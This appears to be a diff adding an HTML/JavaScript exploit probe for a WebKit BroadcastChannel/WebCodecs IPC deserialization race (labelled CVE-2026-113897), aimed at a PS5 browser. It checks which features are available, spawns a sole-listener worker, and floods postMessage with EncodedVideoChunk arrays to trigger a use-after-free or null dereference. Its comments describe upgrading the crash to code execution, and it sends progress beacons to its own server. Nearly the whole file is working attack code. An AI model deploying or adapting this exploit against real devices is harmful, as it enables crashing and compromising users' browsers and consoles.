@@ -1,0 +1,174 @@
+<!DOCTYPE html>
+<html><body style="background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;font-size:12px">
+<script>
+'use strict';
+// p886 — BroadcastChannel/WebCodecs IPC-deserialize race (CVE-2026-113897,
+// bug 322743, fix 5a14691684, fixed in Safari 27.2 / WSA-2026-0007).
+//
+// ROOT CAUSE (from the fix commit text):
+//   WebBroadcastChannelRegistry::postMessage() hands the SAME
+//   SerializedScriptValue to postMessageLocally() and to the IPC
+//   encoder for the NetworkProcess. postMessageLocally() clones for
+//   every local recipient except the LAST, which receives the value
+//   itself. When the last recipient lives on a WORKER thread, its
+//   deserialization (destructive: moves members out of
+//   SerializedScriptValueInternals; readWebCodecsEncodedVideoChunk()
+//   moves Ref<WebCodecsEncodedVideoChunkStorage> out of
+//   serializedVideoChunks) runs CONCURRENTLY with the main thread's
+//   IPC encode. The encoder derefs moved-from (null) Ref -> fault at
+//   +0x8 (WebCodecsEncodedVideoChunkStorage::m_data), or freed storage.
+//
+// TRIGGER: BroadcastChannel postMessage of EncodedVideoChunk[] where
+//   the ONLY listener is a Worker; forwarded to NetworkProcess during
+//   the same call.
+//
+// On iOS: WebContent crash at addr 0x8, 400 rounds. DoS->ACE upgrade =
+// reclaim the freed storage slot between worker's move and the encode.
+//
+// PS5 preconditions: BroadcastChannel PRESENT (p864), Workers PRESENT
+// (p601). WebCodecs = UNTESTED. HTTP origin (we serve https — ok).
+var out = document.body;
+function say(m){ out.textContent += '\n' + m; }
+function bk(tag,d){ try{ new Image().src='/beacon/p886-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(); }catch(e){} say('['+tag+'] '+d); }
+
+function main(){
+  bk('BOOT','BroadcastChannel/WebCodecs IPC race (CVE-2026-113897)');
+
+  // ---------- S1: census ----------
+  var census = {
+    BroadcastChannel: typeof BroadcastChannel,
+    Worker:           typeof Worker,
+    VideoEncoder:     typeof VideoEncoder,
+    VideoDecoder:     typeof VideoDecoder,
+    VideoFrame:       typeof VideoFrame,
+    EncodedVideoChunk:typeof EncodedVideoChunk,
+    EncodedAudioChunk:typeof EncodedAudioChunk,
+    AudioDecoder:     typeof AudioDecoder
+  };
+  bk('S1', JSON.stringify(census));
+  if (census.EncodedVideoChunk === 'undefined'){
+    // Fallback: try AudioDecoder chunks — same serializer family
+    if (census.EncodedAudioChunk === 'undefined'){
+      bk('CLOSED', 'no WebCodecs chunk types on 14.23 — CVE-113897 unreachable (serializer vector absent)');
+      return;
+    }
+    bk('S1b', 'no VideoChunk but AudioChunk present — audio fallback');
+  }
+
+  // ---------- S2: standalone EncodedVideoChunk construction ----------
+  var chunkTypes = [];
+  try{
+    var buf = new ArrayBuffer(4096);
+    new Uint8Array(buf)[0] = 0x63;
+    var chunk = new EncodedVideoChunk({ type:'key', timestamp:0, duration:1000, data: buf });
+    chunkTypes.push('videoctor:byteLength=' + chunk.byteLength + ' type=' + chunk.type + ' ts=' + chunk.timestamp);
+  }catch(e){
+    chunkTypes.push('videoctor-ERR:' + String(e).slice(0,40));
+  }
+  if (census.EncodedAudioChunk !== 'undefined'){
+    try{
+      var abuf = new ArrayBuffer(1024);
+      new Uint8Array(abuf)[0] = 0x61;
+      var achunk = new EncodedAudioChunk({ type:'key', timestamp:0, data: abuf });
+      chunkTypes.push('audioctor:byteLength=' + achunk.byteLength);
+    }catch(e){
+      chunkTypes.push('audioctor-ERR:' + String(e).slice(0,40));
+    }
+  }
+  bk('S2', chunkTypes.join(' | '));
+  if (String(chunkTypes[0]).indexOf('ERR') >= 0){
+    bk('CLOSED', 'chunk ctor rejected — cannot weaponize serializer');
+    return;
+  }
+
+  // ---------- S3: worker sole-recipient setup ----------
+  var chName = 'p886r';
+  var workerReady = false;
+  var worker = null;
+  try{
+    var seed = '(' + function(){
+      var ch = new BroadcastChannel('p886r');
+      ch.onmessage = function(e){
+        // destructive deserialize happens HERE, on the worker thread.
+        // just sink the event — never touch [.chunks] (avoid extra refpath)
+      };
+    }.toString() + ')()';
+    worker = new Worker(URL.createObjectURL(new Blob([seed], {type:'text/javascript'})));
+    workerReady = true;
+  }catch(e){
+    bk('S3-ERR', 'worker-blob create failed: ' + String(e).slice(0, 50));
+  }
+  if (!workerReady){
+    // fallback to served file — /p886_worker.js route
+    try{
+      worker = new Worker('/p886_worker.js');
+      workerReady = true;
+      bk('S3', 'worker file-fallback spawned');
+    }catch(e2){
+      bk('S3-ERR', 'worker file also failed: ' + String(e2).slice(0, 50));
+      bk('CLOSED', 'no worker on 14.23');
+      return;
+    }
+  }else{
+    bk('S3', 'worker blob spawned OK');
+  }
+  var workerLand = 0;
+  worker.onmessage = function(e){ workerLand = e.data && e.data.landed || 0; };
+
+  // ---------- S3A: control — main-thread sole recipient (no race) ----------
+  try{
+    var mainOnly = new BroadcastChannel('p886main');
+    var got = 0;
+    mainOnly.onmessage = function(e){ got++; };
+    var preChunk = new EncodedVideoChunk({ type:'key', timestamp:0, data: new ArrayBuffer(256) });
+    for (var k = 0; k < 50; k++){
+      mainOnly.postMessage({ n:k, chunks:[preChunk] });
+    }
+    setTimeout(function(){
+      bk('S3A', 'main-thread-only 50 postMsg arrived=' + got + ' (expect 50, no crash)');
+    }, 400);
+  }catch(e){
+    bk('S3A-ERR', String(e).slice(0, 50));
+  }
+
+  // ---------- S4: THE RACE ----------
+  // worker is the ONLY listener on 'p886r'; every postMessage routes the
+  // (un-cloned, last-recipient) SSV decode on the worker thread CONCURRENT
+  // with the main-thread IPC encode. 400 rounds per PoC; we push 2000,
+  // beacon progress every 100 — the last progress beacon names the round
+  // of death if the race fires.
+  var ch = new BroadcastChannel(chName);
+  var rounds = 2000;
+  var r0 = 0;
+  function raceLoop(){
+    for (var r = r0; r < rounds; r++){
+      try{
+        var arr = [];
+        for (var c = 0; c < 8; c++){
+          arr.push(new EncodedVideoChunk({
+            type:'key', timestamp: r*1000 + c,
+            data: new ArrayBuffer(2048 + c * 64)
+          }));
+        }
+        ch.postMessage({ t:'r', n:r, chunks: arr });
+      }catch(e){
+        bk('S4-ERR', 'round=' + r + ': ' + String(e).slice(0, 50));
+        return;
+      }
+      if ((r % 100) === 99){
+        bk('P', 'round=' + (r+1) + '/' + rounds);
+        setTimeout(raceLoop, 0);       // yield to give IPC encode the floor
+        r0 = r + 1;
+        return;
+      }
+    }
+    bk('S4', 'ALL ' + rounds + ' rounds completed without crash');
+    bk('S5', 'worker landed count=' + workerLand);
+    bk('DONE', 'race window closed clean — IPC encode may not exist for BroadcastChannel on PS5 (no NetworkProcess forward), or race sanitizer present');
+  }
+  setTimeout(raceLoop, 500);
+}
+main();
+</script>
+</body>
+</html>
